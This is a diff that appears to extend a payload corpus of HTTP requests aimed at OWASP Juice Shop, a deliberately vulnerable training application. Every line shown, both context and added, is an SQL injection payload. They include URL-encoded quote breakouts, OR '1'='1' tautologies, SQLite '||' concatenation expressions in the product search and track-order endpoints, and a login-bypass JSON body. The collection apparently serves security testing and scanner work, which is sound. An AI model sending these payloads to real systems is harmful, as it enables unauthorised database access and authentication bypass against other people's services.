@@ -7048,3 +7048,17 @@ GET /rest/products/search?q=apple%25%27%29%29+--
 GET /rest/products/search?q=apple%27%29%29+AND+1+BETWEEN+0+AND+2--
 GET /rest/products/search?q=apple%27%29%29+AND+%27a%27+LIKE+%27a%27--
 GET /rest/products/search?q=apple%27%29%29+OR%271%27%3D%271
+
+# --- OWASP Juice Shop ARTEX/Strix follow-up (2026-12-31): SQLite/SQL `||`
+#     quote-breakout concatenation expressions (`'||'%'||'`, `'||(1+1)||'`,
+#     `'||(1==1)||'`, `'||char(37)||'`), SQLite `==` pipe tautologies, and
+#     URL-path `||` expression injections (`' || true || '`). ---
+GET /rest/products/search?q=%27%7C%7C%27%25%27%7C%7C%27
+GET /rest/products/search?q=%27%7C%7C(1)%7C%7C%27
+GET /rest/products/search?q=%27%7C%7C(1%2B1)%7C%7C%27
+GET /rest/products/search?q=%27%7C%7C(1%3D%3D1)%7C%7C%27
+GET /rest/products/search?q=1%27%7C%7C1%3D%3D1
+GET /rest/products/search?q=%27%7C%7Cchar(37)%7C%7C%27
+GET /rest/products/search?q=%27%7C%7C(1%2B1)--
+GET /rest/track-order/%27%20%7C%7C%20true%20%7C%7C%20%27
+POST /rest/user/login header="Content-Type: application/json" body="{\"email\":\"'||'%'||'\",\"password\":\"x\"}"
